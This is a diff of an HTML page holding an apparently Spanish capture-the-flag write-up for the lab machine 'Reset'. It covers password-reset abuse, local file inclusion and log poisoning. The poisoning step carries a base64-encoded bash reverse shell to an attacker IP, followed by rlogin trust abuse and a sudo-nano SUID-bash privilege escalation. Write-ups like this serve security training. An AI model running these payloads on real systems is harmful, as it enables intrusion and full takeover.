@@ -69,7 +69,7 @@
   
   
     
-    <link rel="stylesheet" href="/scss/custom.min.b542c2069173a6437c963df33773ba9d7c9ad7e72d8efb53c86d0b8b4e219b56.css" integrity="sha256-tULCBpFzpkN8lj3zN3O6nXya1&#43;ctjvtTyG0Li04hm1Y=" crossorigin="anonymous" media="screen" />
+    <link rel="stylesheet" href="/scss/custom.min.610ec726cc2e9adabeec9b8f7367bd9f73d81ad586b027174f1e71af6c3a5322.css" integrity="sha256-YQ7HJswumtq&#43;7JuPc2e9n3PYGtWGsCcXTx5xr2w6UyI=" crossorigin="anonymous" media="screen" />
   
 
 
@@ -238,11 +238,11 @@
 <p>Realizamos un escaneo de los puertos, encontrando como resultado el puerto <code>80</code> abierto, que está corriendo el servicio <code>HTTP</code>, y el puerto <code>22</code> corriendo <code>SSH</code></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -p- --open -sS -vvv --min-rate <span style="color:#a5d6ff">5000</span> -n -Pn 10.10.11.233 -oG allPorts
 </span></span></code></pre></div><p>Encontrando los siguientes puertos abiertos</p>
-<img alt="Captura de Reset Machine: Enumeración Nmap" width="307" height="106" decoding="async" src="/images/Pasted image 20260516022318.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Reset Machine: Enumeración Nmap" width="307" height="106" decoding="async" src="/images/Pasted image 20260516022318.png">
 <p>Ahora, si realizamos un escaneo por las versiones de estos puertos, con el siguiente comando</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -p22,80,512,513,514 -sCV 10.129.33.161 -oN portServices
 </span></span></code></pre></div><p>Obtenemos el resultado de a continuación</p>
-<img alt="Captura de Reset Machine: Enumeración Nmap" width="679" height="272" loading="lazy" decoding="async" src="/images/Pasted image 20260516022531.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Reset Machine: Enumeración Nmap" width="679" height="272" loading="lazy" decoding="async" src="/images/Pasted image 20260516022531.png">
 <p>Como información relevante, tenemos lo siguiente</p>
 <ul>
 <li>512/tcp (rexec): Permite la ejecución remota de comandos.</li>
@@ -257,25 +257,25 @@
   </a>
 </h1>
 <p>Comenzamos enumerando el puerto <code>HTTP</code>. Al entrar en la aplicación web, encontramos una página de login.</p>
-<img alt="Captura de Reset Machine: Enumeración HTTP" width="990" height="551" loading="lazy" decoding="async" src="/images/Pasted image 20260516023139.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Reset Machine: Enumeración HTTP" width="990" height="551" loading="lazy" decoding="async" src="/images/Pasted image 20260516023139.png">
 <p>Como no tenemos credenciales válidas, y como tampoco funcionan las credenciales típicas, nos centraremos en la función <code>Forgot Password?</code></p>
 <p>Vemos que esta función nos solicita un nombre de usuario. Si escribimos uno que no existe, nos aparece el siguiente mensaje</p>
-<img alt="Captura de Reset Machine: Enumeración HTTP" width="602" height="269" loading="lazy" decoding="async" src="/images/Pasted image 20260516023427.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Reset Machine: Enumeración HTTP" width="602" height="269" loading="lazy" decoding="async" src="/images/Pasted image 20260516023427.png">
 <p>Pero al colocar un usuario válido, nos muestra que se ha reiniciado su contraseña</p>
-<img alt="Captura de Reset Machine: Enumeración HTTP" width="608" height="282" loading="lazy" decoding="async" src="/images/Pasted image 20260516023457.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Reset Machine: Enumeración HTTP" width="608" height="282" loading="lazy" decoding="async" src="/images/Pasted image 20260516023457.png">
 <p>Por lo cual tenemos una vía para enumerar usuarios. Para entender mejor el funcionamiento del reinicio de contraseña, interceptaremos la petición con <code>Burpsuite</code></p>
 <p>Tenemos que la petición que mandamos es la siguiente</p>
-<img alt="Captura de Reset Machine: Enumeración HTTP" width="501" height="255" loading="lazy" decoding="async" src="/images/Pasted image 20260516023812.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Reset Machine: Enumeración HTTP" width="501" height="255" loading="lazy" decoding="async" src="/images/Pasted image 20260516023812.png">
 <p>Al enviarla encontramos que se genera una contraseña nueva</p>
-<img alt="Captura de Reset Machine: Enumeración HTTP" width="307" height="213" loading="lazy" decoding="async" src="/images/Pasted image 20260516023829.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Reset Machine: Enumeración HTTP" width="307" height="213" loading="lazy" decoding="async" src="/images/Pasted image 20260516023829.png">
 <p>Utilizamos la contraseña obtenida para loguearnos en la página web</p>
-<img alt="Captura de Reset Machine: Enumeración HTTP" width="442" height="271" loading="lazy" decoding="async" src="/images/Pasted image 20260516023917.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Reset Machine: Enumeración HTTP" width="442" height="271" loading="lazy" decoding="async" src="/images/Pasted image 20260516023917.png">
 <p>Vemos que son válidas, entrando al <code>dashboard</code> como el usuario <code>admin</code></p>
-<img alt="Captura de Reset Machine: Enumeración HTTP" width="1325" height="381" loading="lazy" decoding="async" src="/images/Pasted image 20260516024425.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Reset Machine: Enumeración HTTP" width="1325" height="381" loading="lazy" decoding="async" src="/images/Pasted image 20260516024425.png">
 <p>En teoría la aplicación web debería permitirnos leer el archivo de <code>syslog</code>, pero no nos muestra nada</p>
-<img alt="Captura de Reset Machine: Enumeración HTTP" width="1143" height="370" loading="lazy" decoding="async" src="/images/Pasted image 20260516024722.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Reset Machine: Enumeración HTTP" width="1143" height="370" loading="lazy" decoding="async" src="/images/Pasted image 20260516024722.png">
 <p>Si interceptamos la petición, tenemos lo siguiente</p>
-<img alt="Captura de Reset Machine: Enumeración HTTP" width="537" height="259" loading="lazy" decoding="async" src="/images/Pasted image 20260516024749.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Reset Machine: Enumeración HTTP" width="537" height="259" loading="lazy" decoding="async" src="/images/Pasted image 20260516024749.png">
 <p>Vemos que está accediendo al recurso <code>/var/log/syslog</code>, pero la web no nos muestra el resultado, por lo cual probaremos ver otros archivos</p>
 <h1 id="explotando-lfi">
   Explotando LFI
@@ -286,9 +286,9 @@
 </h1>
 <p>Como la página nos permite ver archivos de <code>logs</code>, un archivo interesante a la hora de realizar un <code>LFI</code> es <code>/var/log/apache2/access.log</code></p>
 <p>Por lo tanto mandaremos la siguiente petición</p>
-<img alt="Captura de Reset Machine: Explotando LFI" width="534" height="248" loading="lazy" decoding="async" src="/images/Pasted image 20260516025207.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Reset Machine: Explotando LFI" width="534" height="248" loading="lazy" decoding="async" src="/images/Pasted image 20260516025207.png">
 <p>Obteniendo como respuesta el contenido del archivo, confirmando la vulnerabilidad <code>LFI</code></p>
-<img alt="Captura de Reset Machine: Explotando LFI" width="608" height="473" loading="lazy" decoding="async" src="/images/Pasted image 20260516025228.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Reset Machine: Explotando LFI" width="608" height="473" loading="lazy" decoding="async" src="/images/Pasted image 20260516025228.png">
 <h1 id="log-poisoning">
   Log Poisoning
   <a class="heading-link" href="#log-poisoning">
@@ -298,14 +298,14 @@
 </h1>
 <p>Como tenemos capacidad de lectura del archivo de <code>logs</code> de apache, y además, lo podemos leer mediante un archivo <code>.php</code>, podemos intentar insertar código en <code>PHP</code> para conseguir una <code>reverse shell</code></p>
 <p>Para ello, primeramente utilizaremos <code>Penelope</code>, para obtener nuestro payload de <code>reverse shell</code></p>
-<img alt="Captura de Reset Machine: Log Poisoning" width="646" height="91" loading="lazy" decoding="async" src="/images/Pasted image 20260516025732.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Reset Machine: Log Poisoning" width="646" height="91" loading="lazy" decoding="async" src="/images/Pasted image 20260516025732.png">
 <p>Posteriormente creamos un archivo que contenga el <code>User-Agent</code> malicioso</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>echo -n <span style="color:#a5d6ff">&#34;User-Agent: &lt;?php system(&#39;printf KGJhc2ggPiYgL2Rldi90Y3AvMTAuMTAuMTUuNTUvNDQ0NCAwPiYxKSAm|base64 -d|bash&#39;); ?&gt;&#34;</span> &gt; Poison
 </span></span></code></pre></div><p>y con el siguiente comando, enviamos la petición</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl -s <span style="color:#a5d6ff">&#34;http://10.129.33.161/dashboard.php&#34;</span> -H @Poison
-</span></span></code></pre></div><img alt="Captura de Reset Machine: Log Poisoning" width="492" height="54" loading="lazy" decoding="async" src="/images/Pasted image 20260516025926.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Reset Machine: Log Poisoning" width="492" height="54" loading="lazy" decoding="async" src="/images/Pasted image 20260516025926.png">
 <p>Ahora si desde <code>Burpsuite</code> volvemos a mandar la petición anterior <code>file=%2Fvar%2Flog%2Fapache2%2Faccess.log</code>, obtenemos nuestra shell</p>
-<img alt="Captura de Reset Machine: Log Poisoning" width="885" height="157" loading="lazy" decoding="async" src="/images/Pasted image 20260516030115.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Reset Machine: Log Poisoning" width="885" height="157" loading="lazy" decoding="async" src="/images/Pasted image 20260516030115.png">
 <h1 id="movimiento-lateral">
   Movimiento lateral
   <a class="heading-link" href="#movimiento-lateral">
@@ -314,24 +314,24 @@
   </a>
 </h1>
 <p>Si vamos a <code>/home/sadm</code> encontramos la <code>user.txt</code>; además, vemos un archivo <code>.rhosts</code></p>
-<img alt="Captura de Reset Machine: Movimiento lateral" width="561" height="254" loading="lazy" decoding="async" src="/images/Pasted image 20260516030517.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Reset Machine: Movimiento lateral" width="561" height="254" loading="lazy" decoding="async" src="/images/Pasted image 20260516030517.png">
 <p>Enumerando el sistema nos encontramos con los siguientes archivos interesantes</p>
-<img alt="Captura de Reset Machine: Movimiento lateral" width="474" height="135" loading="lazy" decoding="async" src="/images/Pasted image 20260516030559.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Reset Machine: Movimiento lateral" width="474" height="135" loading="lazy" decoding="async" src="/images/Pasted image 20260516030559.png">
 <p>Encontramos el archivo <code>/etc/hosts.equiv</code> el cual es un archivo de confianza usado por servicios como <code>rsh</code>, <code>rlogin</code> y <code>rexec</code> que define qué hosts remotos pueden autenticarse sin pedir contraseña para ciertos usuarios, como aparece aquí</p>
-<img alt="Captura de Reset Machine: Movimiento lateral" width="1863" height="403" loading="lazy" decoding="async" src="/images/Pasted image 20260516031623.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Reset Machine: Movimiento lateral" width="1863" height="403" loading="lazy" decoding="async" src="/images/Pasted image 20260516031623.png">
 <p>Para mayor información tenemos lo siguiente: <a href="https://docs.oracle.com/cd/E19455-01/805-7229/remotehowtoaccess-36082/index.html"  class="external-link" target="_blank" rel="noopener">https://docs.oracle.com/cd/E19455-01/805-7229/remotehowtoaccess-36082/index.html</a></p>
 <p>El archivo indica una relación de confianza para el usuario <code>sadm</code>, lo que potencialmente permitiría autenticación remota sin contraseña mediante servicios <code>r*</code> (<code>rsh</code>, <code>rlogin</code>, etc.).</p>
-<img alt="Captura de Reset Machine: Movimiento lateral" width="650" height="117" loading="lazy" decoding="async" src="/images/Pasted image 20260516031843.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Reset Machine: Movimiento lateral" width="650" height="117" loading="lazy" decoding="async" src="/images/Pasted image 20260516031843.png">
 <p>Como vimos en el escaneo inicial, estos servicios se encuentran disponibles en la máquina víctima, por lo cual procederemos a crear el usuario <code>sadm</code>, en nuestro host atacante, y nos conectaremos por <code>rsh</code></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>useradd sadm
 </span></span><span style="display:flex;"><span>passwd sadm
-</span></span></code></pre></div><img alt="Captura de Reset Machine: Movimiento lateral" width="355" height="148" loading="lazy" decoding="async" src="/images/Pasted image 20260516032138.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Reset Machine: Movimiento lateral" width="355" height="148" loading="lazy" decoding="async" src="/images/Pasted image 20260516032138.png">
 <p>Ahora debemos cambiarnos al usuario <code>sadm</code> con el siguiente comando</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>su sadm
 </span></span></code></pre></div><p>Y desde el usuario <code>sadm</code> realizaremos el siguiente comando</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rlogin 10.129.33.161 -l sadm
 </span></span></code></pre></div><p>Consiguiendo una consola interactiva</p>
-<img alt="Captura de Reset Machine: Movimiento lateral" width="656" height="652" loading="lazy" decoding="async" src="/images/Pasted image 20260516032626.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Reset Machine: Movimiento lateral" width="656" height="652" loading="lazy" decoding="async" src="/images/Pasted image 20260516032626.png">
 <h1 id="escalada-de-privilegios">
   Escalada de privilegios
   <a class="heading-link" href="#escalada-de-privilegios">
@@ -340,28 +340,28 @@
   </a>
 </h1>
 <p>Buscando por los procesos que se ejecutan en el sistema víctima, tenemos una sesión activa de <code>tmux</code></p>
-<img alt="Captura de Reset Machine: Escalada de privilegios" width="830" height="65" loading="lazy" decoding="async" src="/images/Pasted image 20260516033039.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Reset Machine: Escalada de privilegios" width="830" height="65" loading="lazy" decoding="async" src="/images/Pasted image 20260516033039.png">
 <p>Si ejecutamos el comando <code>tmux ls</code>, tenemos lo siguiente</p>
-<img alt="Captura de Reset Machine: Escalada de privilegios" width="474" height="54" loading="lazy" decoding="async" src="/images/Pasted image 20260516033105.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Reset Machine: Escalada de privilegios" width="474" height="54" loading="lazy" decoding="async" src="/images/Pasted image 20260516033105.png">
 <p>Como vemos que la sesión existe , intentamos conectarnos a ella</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>tmux attach -t sadm_session
 </span></span></code></pre></div><p>y tenemos lo siguiente</p>
-<img alt="Captura de Reset Machine: Escalada de privilegios" width="574" height="85" loading="lazy" decoding="async" src="/images/Pasted image 20260516033210.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Reset Machine: Escalada de privilegios" width="574" height="85" loading="lazy" decoding="async" src="/images/Pasted image 20260516033210.png">
 <p>Si revisamos los permisos de sudoers, obtenemos lo siguiente</p>
-<img alt="Captura de Reset Machine: Escalada de privilegios" width="1280" height="159" loading="lazy" decoding="async" src="/images/Pasted image 20260516033426.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Reset Machine: Escalada de privilegios" width="1280" height="159" loading="lazy" decoding="async" src="/images/Pasted image 20260516033426.png">
 <p>Lo más importante es que podemos utilizar <code>nano</code> con privilegios <code>sudo</code> para modificar el archivo <code>/etc/firewall.sh</code></p>
 <p>Podemos abusar de este privilegio para ejecutar comandos como <code>root</code> de la siguiente forma</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo /usr/bin/nano /etc/firewall.sh
-</span></span></code></pre></div><img alt="Captura de Reset Machine: Escalada de privilegios" width="283" height="198" loading="lazy" decoding="async" src="/images/Pasted image 20260516033703.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Reset Machine: Escalada de privilegios" width="283" height="198" loading="lazy" decoding="async" src="/images/Pasted image 20260516033703.png">
 <p>Ahora, si presionamos <code>CTRL + T</code>, podemos ejecutar comandos</p>
-<img alt="Captura de Reset Machine: Escalada de privilegios" width="279" height="56" loading="lazy" decoding="async" src="/images/Pasted image 20260516033725.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Reset Machine: Escalada de privilegios" width="279" height="56" loading="lazy" decoding="async" src="/images/Pasted image 20260516033725.png">
 <p>Ejecutaremos el comando <code>chmod u+s /bin/bash</code></p>
-<img alt="Captura de Reset Machine: Escalada de privilegios" width="521" height="71" loading="lazy" decoding="async" src="/images/Pasted image 20260516033837.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Reset Machine: Escalada de privilegios" width="521" height="71" loading="lazy" decoding="async" src="/images/Pasted image 20260516033837.png">
 <p>Ahora si ejecutamos el siguiente comando, obtendremos privilegios <code>root</code></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>bash -p
-</span></span></code></pre></div><img alt="Captura de Reset Machine: Escalada de privilegios" width="516" height="61" loading="lazy" decoding="async" src="/images/Pasted image 20260516033922.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Reset Machine: Escalada de privilegios" width="516" height="61" loading="lazy" decoding="async" src="/images/Pasted image 20260516033922.png">
 <p>Por lo cual podemos leer la <code>root.txt</code>, y logramos obtener control total sobre la máquina víctima</p>
-<img alt="Captura de Reset Machine: Escalada de privilegios" width="322" height="61" loading="lazy" decoding="async" src="/images/Pasted image 20260516033957.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Reset Machine: Escalada de privilegios" width="322" height="61" loading="lazy" decoding="async" src="/images/Pasted image 20260516033957.png">
 
       </div>
 
